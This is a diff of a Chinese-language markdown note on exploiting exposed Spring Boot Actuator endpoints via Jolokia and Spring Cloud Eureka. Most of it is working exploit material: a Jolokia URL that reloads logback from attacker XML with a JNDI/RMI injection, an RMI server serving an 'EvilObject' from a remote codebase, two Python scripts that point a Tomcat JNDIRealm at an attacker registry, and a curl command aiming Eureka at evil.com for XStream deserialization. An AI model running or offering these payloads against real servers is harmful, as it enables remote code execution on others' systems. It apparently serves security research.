@@ -1,13 +1,11 @@
 
-## 说明
+## Actuators + jolokia
 
-### Actuators + jolokia
+### 存在`logback.xml`
 
-访问`http://localhost:8080/jolokia`，有response并不代表存在漏洞。
-
-必须如下配置logback才能造成XXE和RCE：
 
 1. SpringBoot配置logback默认的文件名是`logback.xml`或`logback-spring.xml`，但是也可以在`application.properties`里配置`logging.config=classpath:logback-aaa.xml`，这样logback的文件名就是`logback-aaa.xml`
+
 2. logback内容配置了`jmxConfigurator`
 
 比如下面的`logback.xml`配置：
@@ -26,8 +24,8 @@
     <jmxConfigurator/>
 </configuration>
 ```
-### EXP
 
+EXP：
 
 ```
 http://localhost:8090/jolokia/exec/ch.qos.logback.classic:Name=default,Type=ch.qos.logback.classic.jmx.JMXConfigurator/reloadByURL/http:!/!/127.0.0.1:8888!/xxx.xml
@@ -37,7 +35,7 @@ xxx.xml内容：
 
 ```
 <configuration>
-	<insertFromJNDI env-entry-name="rmi://127.0.0.1:1099/refObj" as="appName"/>
+	<insertFromJNDI env-entry-name="rmi://127.0.0.1:1099/xxx" as="appName"/>
 </configuration>
 ```
 
@@ -54,10 +52,10 @@ import java.rmi.registry.LocateRegistry;
 public class RMIService {
     public static void main(String args[]) throws Exception {
         Registry registry = LocateRegistry.createRegistry(1099);
-        Reference refObj = new Reference("EvilObject", "EvilObject", "http://127.0.0.1:8888/");
+        Reference refObj = new Reference("EvilObject", "EvilObject", "http://test.joychou.org:8888/");
         ReferenceWrapper refObjWrapper = new ReferenceWrapper(refObj);
-        System.out.println("Binding 'refObjWrapper' to 'rmi://127.0.0.1:1099/refObj'");
-        registry.bind("refObj", refObjWrapper);
+        System.out.println("Binding 'refObjWrapper' to 'rmi://0.0.0.0:1099/xxx'");
+        registry.bind("xxx", refObjWrapper);
     }
 }
 ```
@@ -89,7 +87,87 @@ public class EvilObject {
 }
 ```
 
-### Actuators + Spring Cloud
+### 不存在`logback.xml`
+
+访问`http://localhost:8080/jolokia`，有response貌似可能就存在漏洞。
+
+当然了，存在`logback.xml`也能使用下面的EXP。
+
+EXP:
+
+```py
+import requests as req
+import sys
+
+url = sys.argv[1] + "/jolokia/"
+print(url)
+
+create_JNDIrealm = {
+    "mbean": "Tomcat:type=MBeanFactory",
+    "type": "EXEC",
+    "operation": "createJNDIRealm",
+    "arguments": ["Tomcat:type=Engine"]
+}
+
+set_contextFactory = {
+    "mbean": "Tomcat:realmPath=/realm0,type=Realm",
+    "type": "WRITE",
+    "attribute": "contextFactory",
+    "value": "com.sun.jndi.rmi.registry.RegistryContextFactory"
+}
+
+set_connectionURL = {
+    "mbean": "Tomcat:realmPath=/realm0,type=Realm",
+    "type": "WRITE",
+    "attribute": "connectionURL",
+    "value": "rmi://test.joychou.org:1099/xxx"
+}
+
+stop_JNDIrealm = {
+    "mbean": "Tomcat:realmPath=/realm0,type=Realm",
+    "type": "EXEC",
+    "operation": "stop",
+    "arguments": []
+}
+
+start = {
+    "mbean": "Tomcat:realmPath=/realm0,type=Realm",
+    "type": "EXEC",
+    "operation": "start",
+    "arguments": []
+}
+
+expoloit = [create_JNDIrealm, set_contextFactory, set_connectionURL, stop_JNDIrealm, start]
+
+for i in expoloit:
+    rep = req.post(url, json=i)
+    print rep.json()
+```
+
+换成GET请求：
+
+```py
+import requests as req
+import sys
+
+url = sys.argv[1] + "/jolokia"
+print(url)
+
+
+create_JNDIrealm = '/exec/Tomcat:type=MBeanFactory/createJNDIRealm/Tomcat:type=Engine'
+set_contextFactory = '/write/Tomcat:realmPath=!/realm0,type=Realm/contextFactory/com.sun.jndi.rmi.registry.RegistryContextFactory'
+set_connectionURL = '/write/Tomcat:realmPath=!/realm0,type=Realm/connectionURL/rmi:!/!/test.joychou.org:1099!/xxx'
+stop_JNDIrealm = '/exec/Tomcat:realmPath=!/realm0,type=Realm/stop/'
+start = '/exec/Tomcat:realmPath=!/realm0,type=Realm/start/'
+
+expoloit = [create_JNDIrealm, set_contextFactory, set_connectionURL, stop_JNDIrealm, start]
+
+for i in expoloit:
+    rep = req.get(url + i)
+    print rep.json()
+```
+
+## Actuators + Spring Cloud
 
 Application上要有注解`@EnableEurekaClient`，才能反序列化命令执行。没有注解也能设置env的值。
 
@@ -117,7 +195,7 @@ public class Application {
 }
 ```
 
-### EXP
+EXP：
 
 ```
 curl -d 'eureka.client.serviceUrl.defaultZone=http://evil.com/n/xstream' http://localhost:8090/env
@@ -168,3 +246,5 @@ http://evil.com/n/xstream 的Content-Type需要是`application/xml`格式，内�
 
 - [Exploiting Spring Boot Actuators
 ](https://www.veracode.com/blog/research/exploiting-spring-boot-actuators)
+- [Attack Spring Boot Actuator via jolokia Part 2
+](https://www.anquanke.com/post/id/173265)
